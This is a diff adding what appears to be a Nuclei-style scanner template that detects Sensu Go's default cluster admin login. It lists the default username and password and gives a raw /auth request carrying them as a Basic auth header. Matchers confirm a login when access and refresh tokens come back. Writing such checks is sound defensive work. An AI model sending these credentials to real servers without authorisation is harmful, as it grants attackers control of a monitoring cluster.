@@ -1,0 +1,43 @@
+id: sensu-go-default-login
+name: Sensu Go - Default Login
+author: s4e-io
+severity: high
+description: Sensu Go contains a default login caused by the backend seeding the cluster admin account admin with the password P@ssw0rd! when SENSU_BACKEND_CLUSTER_ADMIN_USERNAME and SENSU_BACKEND_CLUSTER_ADMIN_PASSWORD are not set, letting remote attackers obtain an admin session and control the whole monitoring cluster.
+tags:
+- sensu
+- sensu-go
+- default-login
+- nuclei
+references:
+- https://docs.sensu.io/sensu-go/latest/operations/deploy-sensu/install-sensu/
+- https://docs.sensu.io/sensu-go/latest/operations/control-access/create-read-only-user/
+- https://hub.docker.com/r/sensu/sensu
+info:
+  cwe-id: CWE-522
+  cvss-score: 8.3
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:L
+  imported-from: nuclei
+variables:
+  username: admin
+  password: P@ssw0rd!
+requests:
+- raw:
+  - 'GET /auth HTTP/1.1
+
+    Host: {{Host}}
+
+    Authorization: Basic YWRtaW46UEBzc3cwcmQh
+
+
+    '
+  redirects: true
+  max-redirects: 2
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - regex("\"access_token\"\\s*:\\s*\"eyJ", body)
+    - contains_all(body, "\"refresh_token\"", "\"expires_at\"")
+    - contains(content_type, "json")
+    - status_code == 200
